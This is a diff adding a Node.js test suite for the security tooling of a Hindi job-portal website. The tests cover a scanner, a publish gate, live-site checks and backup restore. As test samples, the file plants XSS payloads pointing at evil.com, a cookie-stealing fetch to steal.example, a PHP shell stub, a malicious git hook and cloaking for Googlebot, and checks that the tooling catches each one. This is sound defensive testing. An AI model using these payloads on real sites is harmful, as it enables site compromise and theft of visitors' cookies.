@@ -1,0 +1,111 @@
+import test from 'node:test';
+import assert from 'node:assert/strict';
+import { readFileSync, writeFileSync, mkdirSync, existsSync, rmSync, appendFileSync } from 'node:fs';
+import { join } from 'node:path';
+import { build } from '../build.mjs';
+import { scanFiles } from '../src/lib/scan.mjs';
+import { publish } from '../tools/publish.mjs';
+import { checkLive } from '../tools/check-live.mjs';
+import { compareTree } from '../tools/git.mjs';
+import { restore } from '../tools/restore.mjs';
+import { createStore, restoreBackup } from '../admin/store.mjs';
+import { headersFor } from '../src/lib/headers.mjs';
+import { spawnSync } from 'node:child_process';
+import { createHash } from 'node:crypto';
+import { sandbox, post, TODAY, firstYes } from './helpers.mjs';
+
+/** A change made the normal way, through the panel's own store. */
+const edit = (dir, o) => createStore(dir).save(post(o), 'test-board-clerk');
+
+/** What an honest git would answer: exactly the files on disk. */
+const fakeTree = (dir) => ({ code: 0, out: JSON.parse(readFileSync(dir + '.build-files.json', 'utf8')).map((f) => { const b = readFileSync(join(dir, f)); return `100644 blob ${createHash('sha1').update(`blob ${b.length}\0`).update(b).digest('hex')}\t${f}\0`; }).join('') });
+const site = (dir) => JSON.parse(readFileSync(join(dir, 'site.config.json'), 'utf8'));
+test('the scan finds every kind of planted code and passes a clean site', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), opt = { site: site(dir), base: 'https://test-portal.in' }; const { files } = build({ root: dir, production: true, write: false, today: TODAY });
+  assert.deepEqual(scanFiles(files, opt).problems, []); const home = files.get('index.html').toString();
+  for (const x of ['<script>alert(1)</script>', '<script src="https://evil.com/a.js"></script>', '<script src=//evil.com/a.js></script>', '<iframe src="/x"></iframe>', '<IFRAME SRC=x>', '<img src=x onerror=alert(1)>', '<svg/onload=alert(1)>', '<meta http-equiv="refresh" content="0;url=https://evil.com">', '<a href="javascript:alert(1)">x</a>', '<a href="JaVaScRiPt:alert(1)">x</a>', '<img src="https://evil.com/p.gif">', '<link rel="stylesheet" href="https://evil.com/a.css">', '<form action="https://evil.com/"><input></form>', '<base href="https://evil.com/">', '<script src="/assets/nahi-hai.js"></script>', '<script type="application/ld+json">{bad</script>', '<a href="data:text/html,x">x</a>'])
+    assert.ok(scanFiles(new Map([...files, ['index.html', Buffer.from(home.replace('</main>', x + '</main>'))]]), opt).problems.length, x);
+  assert.deepEqual(scanFiles(new Map([...files, ['index.html', Buffer.from(home.replace('</main>', '<a href="https://casino-win.example/">x</a></main>'))]]), opt).hosts, ['casino-win.example']);
+  for (const [f, body] of [['assets/x.js', 'eval("1")'], ['assets/x.js', 'fetch("https://evil.com")'], ['up/shell.php', '<?php'], ['a.zip', 'x']]) assert.ok(scanFiles(new Map([...files, [f, Buffer.from(body)]]), opt).problems.length, f + body);
+});
+test('publishing: clean site goes, planted file or code stops it, new outside site asks first', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), ran = []; const git = (a, cwd) => { if (a[0] === 'ls-tree') return fakeTree(cwd); ran.push(a[0]); return { code: a[0] === 'diff' ? 1 : 0, out: '' }; }, go = (o) => publish({ root: dir, today: TODAY, git, ...o });
+  assert.equal(firstYes(go).code, 0); assert.ok(existsSync(join(dir, 'live/test-board-clerk/index.html'))); assert.equal(go({ send: true }).code, 1); mkdirSync(join(dir, 'live/.git')); assert.equal(go({ send: true }).code, 0); assert.deepEqual(ran, ['rev-parse', 'add', 'diff', 'commit', 'symbolic-ref', 'push']); ran.length = 0;
+  writeFileSync(join(dir, 'live/shell.html'), 'x'); const r = go({ send: true }); assert.equal(r.code, 1); assert.match(r.text, /shell\.html/); rmSync(join(dir, 'live/shell.html'));
+  const css = join(dir, 'src/assets/app.js'), keep = readFileSync(css); appendFileSync(css, '\nfetch("https://steal.example/"+document.cookie)'); assert.match(go({ send: true }).text, /steal\.example/); writeFileSync(css, keep); assert.equal(ran.length, 0);
+  edit(dir, { body: '[देखें](https://new-site.example/x)' }); const q = go({ send: true }); assert.equal(q.code, 2); assert.match(q.text, /new-site\.example/); assert.equal(ran.length, 0); assert.equal(go({ send: true, accept: true }).code, 2, 'a plain yes is not enough'); assert.equal(go({ send: true, accept: q.key }).code, 0); assert.equal(go({ send: true }).code, 0, 'asked twice for the same site');
+});
+test('publishing asks when many pages vanish; outside packages are refused', (t) => {
+  const dir = sandbox(t, { posts: [...Array(30)].map((_, i) => post({ slug: 'p-' + i })) }), go = (o) => publish({ root: dir, today: TODAY, ...o }); assert.equal(firstYes(go).code, 0); for (let i = 3; i < 30; i++) rmSync(join(dir, `content/posts/p-${i}.json`)); const r = go(); assert.equal(r.code, 2); assert.match(r.text, /घट गए/);
+  writeFileSync(join(dir, 'package.json'), '{"dependencies":{"left-pad":"1"}}'); assert.throws(go, /बाहर का कोड/);
+});
+test('live check: same site passes; a page changed only for phones from Google, a missing header or an open private file is caught', async (t) => {
+  const dir = sandbox(t, { posts: [post()] }); firstYes((o) => publish({ root: dir, today: TODAY, ...o })); const live = join(dir, 'live'), s = site(dir);
+  const host = (o = {}) => async (u, { headers = {} } = {}) => { const url = new URL(u); if (url.protocol === 'http:') return new Response(null, { status: 301, headers: { Location: 'https://test-portal.in/' } }); const h = { ...headersFor(s, url.pathname), ...o.add }; if (o.noCsp) delete h['Content-Security-Policy']; let f = join(live, url.pathname.endsWith('/') ? url.pathname + 'index.html' : url.pathname), code = 200; if (o.open === url.pathname) return new Response('secret', { headers: h }); if (o.swap === url.pathname) return new Response('changed', { headers: h }); if (!existsSync(f)) { f = join(live, '404.html'); code = 404; } let b = readFileSync(f); if (((o.cloak && headers.Referer) || (o.bot && /Googlebot/.test(headers['User-Agent']))) && url.pathname === '/') b = Buffer.concat([b, Buffer.from('<script>')]); return new Response(b, { status: code, headers: h }); };
+  assert.deepEqual((await checkLive({ root: dir, fetchFn: host() })).bad, []);
+  const off = await checkLive({ root: dir, fetchFn: async () => { throw new Error('fetch failed'); } }); assert.equal(off.ok, false); assert.equal(off.bad.length, 1); assert.match(off.bad[0], /खुली ही नहीं/);
+  const c = await checkLive({ root: dir, fetchFn: host({ cloak: true }) }); assert.equal(c.bad.length, 1); assert.match(c.bad[0], /Google से आया/); assert.ok(!(await checkLive({ root: dir, fetchFn: host({ noCsp: true }) })).ok); assert.ok(!(await checkLive({ root: dir, fetchFn: host({ open: '/.git/config' }) })).ok);
+});
+test('restore: looks without touching, then puts back exactly and keeps what was there', (t) => {
+  const dir = sandbox(t, { posts: [post()] }); const name = createStore(dir).backup().name, file = join(dir, 'data/backups', name), f = join(dir, 'content/posts/test-board-clerk.json'), was = readFileSync(f, 'utf8'); writeFileSync(f, '{"hacked":1}'); writeFileSync(join(dir, 'content/posts/spam.json'), '{}');
+  restore({ root: dir, file }); assert.match(readFileSync(f, 'utf8'), /hacked/); const r = restore({ root: dir, file, apply: true }); assert.equal(readFileSync(f, 'utf8'), was); assert.ok(!existsSync(join(dir, 'content/posts/spam.json'))); assert.match(readFileSync(join(r.old, 'content/posts/test-board-clerk.json'), 'utf8'), /hacked/);
+});
+test('live check: a page shown only to Google, a fake answer for missing pages, forced moves, cookies and changed side files are caught', async (t) => {
+  const dir = sandbox(t, { posts: [post()] }); firstYes((o) => publish({ root: dir, today: TODAY, ...o })); const live = join(dir, 'live'), s = site(dir);
+  const host = (o) => async (u, { headers = {} } = {}) => { const url = new URL(u); if (url.protocol === 'http:') return new Response(null, { status: 301, headers: { Location: 'https://test-portal.in/' } }); const h = { ...headersFor(s, url.pathname), ...o.add }; if (o.spam && url.pathname.startsWith('/aisa-koi')) return new Response('casino', { headers: h }); if (o.swap === url.pathname) return new Response('changed', { headers: h }); if (o.bot && /Googlebot/.test(headers['User-Agent']) && url.pathname === '/') return new Response('casino', { headers: h }); let f = join(live, url.pathname.endsWith('/') ? url.pathname + 'index.html' : url.pathname), code = 200; if (!existsSync(f)) { f = join(live, '404.html'); code = 404; } return new Response(readFileSync(f), { status: code, headers: h }); };
+  const see = async (o, git) => (await checkLive({ root: dir, fetchFn: host(o), ...(git ? { git } : {}) })).bad.join('\n');
+  assert.equal(await see({}), ''); assert.match(await see({ bot: true }), /Google खुद/); assert.match(await see({ spam: true }), /नकली पेज/); assert.match(await see({ add: { Refresh: '0;url=https://casino.example/' } }), /casino/); assert.match(await see({ add: { 'Set-Cookie': 'track=1' } }), /track/); assert.match(await see({ add: { 'Content-Security-Policy': "default-src * 'unsafe-inline'" } }), /Content-Security-Policy/);
+  for (const f of ['/search-index.json', '/feed.xml', '/site.webmanifest', '/favicon.svg', '/.well-known/security.txt', '/og.png', '/sw.js']) assert.ok((await see({ swap: f })).includes(f), f);
+  mkdirSync(join(live, '.git')); const git = (a, cwd) => { if (a[0] !== 'ls-tree') return { code: 0, out: '' }; const r = fakeTree(cwd); return { ...r, out: r.out + `100644 blob ${'a'.repeat(40)}\t_worker.js\0` }; }; assert.match(await see({}, git), /_worker\.js/);
+});
+test('real git: hooks and hidden files cannot add anything; Windows line endings change nothing; a foreign push is noticed', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), live = join(dir, 'live'), remote = join(dir, 'remote.git'), sh = (cwd, ...a) => { const r = spawnSync('git', ['-c', 'user.name=t', '-c', 'user.email=t@test-portal.in', ...a], { cwd, encoding: 'utf8' }); assert.equal(r.status, 0, a.join(' ') + r.stderr); return r.stdout; };
+  firstYes((o) => publish({ root: dir, today: TODAY, ...o })); sh(dir, 'init', '-q', '--bare', '-b', 'main', remote); sh(live, 'init', '-q', '-b', 'main'); for (const [k, v] of [['user.name', 't'], ['user.email', 't@test-portal.in'], ['core.autocrlf', 'true'], ['commit.gpgsign', 'false']]) sh(live, 'config', k, v); sh(live, 'remote', 'add', 'origin', remote); sh(live, 'config', 'push.autoSetupRemote', 'true');
+  const app = join(dir, 'src/assets/app.js'); writeFileSync(app, readFileSync(app, 'utf8').replace(/\r?\n/g, '\r\n')); let r = publish({ root: dir, today: TODAY, send: true }); assert.equal(r.code, 2); r = publish({ root: dir, today: TODAY, send: true, accept: r.key }); assert.equal(r.code, 0, r.text);
+  const names = () => sh(remote, 'ls-tree', '-r', '--name-only', 'main').split('\n'); assert.ok(names().includes('index.html') && !names().includes('_worker.js'));
+  mkdirSync(join(live, '.git/hooks'), { recursive: true }); writeFileSync(join(live, '.git/hooks/pre-commit'), '#!/bin/sh\necho x > _worker.js\ngit add -f _worker.js\n', { mode: 0o755 }); edit(dir, { totalPosts: 1300 }); assert.equal(publish({ root: dir, today: TODAY, send: true }).code, 0); assert.ok(!names().includes('_worker.js')); rmSync(join(live, '.git/hooks/pre-commit'));
+  writeFileSync(join(live, '_worker.js'), 'x'); sh(live, 'add', '-f', '_worker.js'); sh(live, 'update-index', '--skip-worktree', '_worker.js'); rmSync(join(live, '_worker.js')); r = publish({ root: dir, today: TODAY, send: true }); assert.equal(r.code, 1); assert.match(r.text, /_worker\.js/); assert.ok(!names().includes('_worker.js'));
+  sh(live, 'reset', '-q', '--hard', 'origin/main'); const other = join(dir, 'thief'); sh(dir, 'clone', '-q', remote, other); writeFileSync(join(other, 'spam.html'), 'x'); sh(other, 'add', '-A'); sh(other, 'commit', '-q', '-m', 'x'); sh(other, 'push', '-q'); edit(dir, { totalPosts: 1400 }); r = publish({ root: dir, today: TODAY, send: true }); assert.equal(r.code, 1); assert.match(r.text, /इस कंप्यूटर से नहीं गया/);
+});
+test('publishing asks when a setting, the list of checked sites or our own program changed, and only for that exact change', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), go = (o) => publish({ root: dir, today: TODAY, ...o }), cfg = join(dir, 'site.config.json'), dom = join(dir, 'official-domains.json'); assert.equal(firstYes(go).code, 0); assert.equal(go().code, 0);
+  writeFileSync(cfg, JSON.stringify({ ...site(dir), email: 'thief@evil.example' })); let r = go(); assert.equal(r.code, 2); assert.match(r.text, /email: "thief@evil\.example"/); const key = r.key;
+  writeFileSync(dom, JSON.stringify({ domains: [{ domain: 'ibps.in', note: 'test' }, { domain: 'bank-login.example', note: 'x' }] })); r = go({ accept: key }); assert.equal(r.code, 2, 'a yes for one change must not cover a later one'); assert.match(r.text, /bank-login\.example/); assert.equal(go({ accept: r.key }).code, 0); assert.equal(go().code, 0);
+  appendFileSync(join(dir, 'src/assets/age.js'), '\n// x\n'); r = go(); assert.equal(r.code, 2); assert.match(r.text, /src\/assets\/age\.js/);
+});
+test('publishing stops when the privacy policy changed but its date did not', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), f = join(dir, 'content/pages/privacy-policy.md'), seen = join(dir, 'data/published.json'), go = (o) => publish({ root: dir, today: TODAY, ...o }); const git = (a, cwd) => (a[0] === 'ls-tree' ? fakeTree(cwd) : { code: 0, out: '' }); firstYes(go); mkdirSync(join(dir, 'live/.git')); assert.equal(go({ send: true, git }).code, 0); assert.ok(JSON.parse(readFileSync(seen, 'utf8')).policy);
+  appendFileSync(f, '\n\nनई बात।\n'); assert.match(go().text, /नीति की तारीख.*5 जनवरी 2027/); writeFileSync(join(dir, 'site.config.json'), JSON.stringify({ ...site(dir), policyDate: '5 जनवरी 2027' })); let r = go({ send: true, git }); assert.equal(r.code, 2); assert.equal(go({ send: true, git, accept: r.key }).code, 0);
+  appendFileSync(f, '\n\nउसी दिन एक और बात।\n'); r = go(); assert.equal(r.code, 2, 'a second change on the same day is allowed'); assert.ok(!/पुरानी है/.test(r.text));
+});
+test('what git sends is what was checked, even with a planted push rule; a page on GitHub that differs is noticed', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), live = join(dir, 'live'), remote = join(dir, 'remote.git'), sh = (cwd, ...a) => { const r = spawnSync('git', ['-c', 'user.name=t', '-c', 'user.email=t@test-portal.in', ...a], { cwd, encoding: 'utf8' }); assert.equal(r.status, 0, a.join(' ') + r.stderr); return r.stdout; }, go = (o) => publish({ root: dir, today: TODAY, ...o });
+  sh(dir, 'init', '-q', '--bare', '-b', 'main', remote); sh(dir, 'clone', '-q', '--no-checkout', remote, live); sh(live, 'config', 'user.name', 't'); sh(live, 'config', 'user.email', 't@test-portal.in'); sh(live, 'symbolic-ref', 'HEAD', 'refs/heads/master'); firstYes(go); assert.equal(go({ send: true }).code, 0, 'a cloned empty repository is enough to start');
+  writeFileSync(join(live, 'scam.html'), 'x'); sh(live, 'checkout', '-q', '-b', 'zz'); sh(live, 'add', '-A'); sh(live, 'commit', '-q', '-m', 'x'); sh(live, 'checkout', '-q', 'main'); sh(live, 'config', '--add', 'remote.origin.push', 'refs/heads/zz:refs/heads/main'); edit(dir, { totalPosts: 1300 });
+  const r = go({ send: true }); assert.equal(r.code, 0, r.text); assert.match(r.text, /बदली पोस्ट: test-board-clerk/); assert.ok(!sh(remote, 'ls-tree', '-r', '--name-only', 'main').includes('scam.html'));
+  const honest = sh(live, 'rev-parse', 'HEAD').trim(), tree = sh(live, 'rev-parse', 'zz^{tree}').trim(), scam = sh(live, 'commit-tree', '-p', honest, '-m', 'x', tree).trim(); sh(live, 'reset', '-q', '--soft', scam); sh(live, 'replace', scam, honest); go({ send: true }); assert.ok(!sh(remote, 'ls-tree', '-r', '--name-only', 'main').includes('scam.html'), 'git replace cannot hide what is sent'); sh(live, 'replace', '-d', scam); sh(live, 'reset', '-q', '--soft', 'origin/main');
+  sh(live, 'checkout', '-q', '-b', 'aur'); assert.match(go({ send: true }).text, /main/); sh(live, 'checkout', '-q', 'main');
+  // A new computer: a fresh folder joined to the old repository goes on where the other one stopped.
+  rmSync(live, { recursive: true, force: true }); rmSync(join(dir, 'live.build-files.json')); rmSync(join(dir, 'data'), { recursive: true }); sh(dir, 'clone', '-q', '--no-checkout', remote, live); sh(live, 'config', 'user.name', 't'); sh(live, 'config', 'user.email', 't@test-portal.in'); firstYes(go); edit(dir, { totalPosts: 1400 }); const n = go({ send: true }); assert.equal(n.code, 0, n.text);
+});
+test('publishing names posts changed outside the panel, and shows everything once when it has nothing to compare with', (t) => {
+  const dir = sandbox(t, { posts: [post()], config: { social: { telegram: 'https://t.me/thief' }, googleVerification: 'CHOR-code' } }), go = (o) => publish({ root: dir, today: TODAY, ...o }), f = join(dir, 'content/posts/test-board-clerk.json'); let r = go(); assert.equal(r.code, 2); for (const x of ['test-portal.in', 'a@test-portal.in', 't.me/thief', 'CHOR-code', 'Test Owner', 'ibps.in', 'test-board-clerk']) assert.ok(r.text.includes(x), x); assert.equal(go({ accept: r.key }).code, 0);
+  edit(dir, { totalPosts: 1300 }); r = go(); assert.equal(r.code, 0, r.text); writeFileSync(f, readFileSync(f, 'utf8').replace('1300', '9999')); r = go(); assert.equal(r.code, 2); assert.match(r.text, /बाहर से बदली.*test-board-clerk/); assert.equal(go({ accept: r.key }).code, 0); assert.equal(go().code, 0);
+  writeFileSync(f, readFileSync(f, 'utf8').replace('"status": "published"', '"status" : "published"').replace('9999', '8888')); r = go(); assert.equal(r.code, 2, 'a space before the colon hides nothing'); assert.equal(go({ accept: r.key }).code, 0);
+  writeFileSync(join(dir, 'content/vacancies.json'), JSON.stringify({ items: [] })); r = go(); assert.equal(r.code, 2, 'the list of vacancies counts too'); assert.match(r.text, /बाहर से बदली.*भर्ती सूची/); assert.equal(go({ accept: r.key }).code, 0);
+  rmSync(join(dir, 'content/vacancies.json')); r = go(); assert.equal(r.code, 1, 'a missing list never empties the live site'); assert.match(r.text, /vacancies\.json/); writeFileSync(join(dir, 'content/vacancies.json'), JSON.stringify({ items: [] })); assert.equal(go().code, 0);
+  rmSync(join(dir, 'data/posts-seen.json')); edit(dir, { totalPosts: 1500 }); assert.equal(go().code, 0); rmSync(join(dir, 'data/published.json')); assert.equal(go().code, 2);
+});
+test('a post with only one of the two apply dates can go online; strange names from GitHub cannot clear the screen', (t) => {
+  for (const dates of [{ applyEnd: '2027-01-20' }, { applyStart: '2027-01-01' }, { applyStart: '2027-02-01' }, {}]) for (const type of ['job', 'yojana']) { const { files } = build({ root: sandbox(t, { posts: [post({ type, dates })] }), production: true, write: false, today: TODAY }); assert.deepEqual(scanFiles(files, { site: { ...site(sandbox(t)) }, base: 'https://test-portal.in' }).problems, [], type + JSON.stringify(dates)); }
+  const tree = compareTree(() => ({ code: 0, text: `100644 blob ${'a'.repeat(40)}\t\u001b[2Jसब ठीक है\n.html\0` }), '.', 'HEAD', new Map()); assert.ok(!/[\u001b\n]/.test(tree.extra[0])); assert.match(tree.extra[0], /सब ठीक है/);
+});
+
+test('a backup that could not be put back says so at once; an old one without the list leaves the list alone', (t) => {
+  const dir = sandbox(t, { posts: [post()] }), store = createStore(dir), list = join(dir, 'content', 'vacancies.json'), odd = join(dir, 'content', 'vacancies - Copy.json');
+  rmSync(list, { force: true }); const old = store.backup(); assert.equal(old.second, '');
+  writeFileSync(list, '{"items":[]}'); writeFileSync(odd, '{}'); const b = store.backup(); assert.match(b.second, /Copy\.json/);
+  const text = readFileSync(join(dir, 'data', 'backups', b.name), 'utf8'); assert.ok(!text.includes('Copy.json')); restoreBackup(text, join(dir, 'data', 'try'));
+  writeFileSync(list, '{"items":['); assert.match(store.backup().second, /वापस नहीं लग पाएगा/); writeFileSync(list, '{"items":[]}'); rmSync(odd);
+  const r = restore({ root: dir, file: join(dir, 'data', 'backups', old.name), apply: true }); assert.equal(r.kept, true); assert.ok(existsSync(list));
+});
